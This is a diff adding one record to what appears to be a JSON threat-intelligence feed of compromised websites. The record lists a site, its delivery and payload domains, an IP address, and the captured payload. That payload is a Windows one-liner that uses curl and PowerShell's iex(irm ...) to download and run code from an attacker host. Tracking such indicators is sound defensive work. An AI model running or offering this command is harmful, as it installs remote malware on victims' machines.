@@ -374,5 +374,36 @@
     ],
     "ReportId": "cmxhgdjo901b80oml9tcgwh64",
     "ScannedAt": "2026-12-10T11:07:37.893000+00:00"
+  },
+  {
+    "UrlDomain": "www.heenacreation.co.in",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "103.133.215.148"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29948418",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxhj2gf801d20omlrnrnekb2",
+    "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
   }
 ]
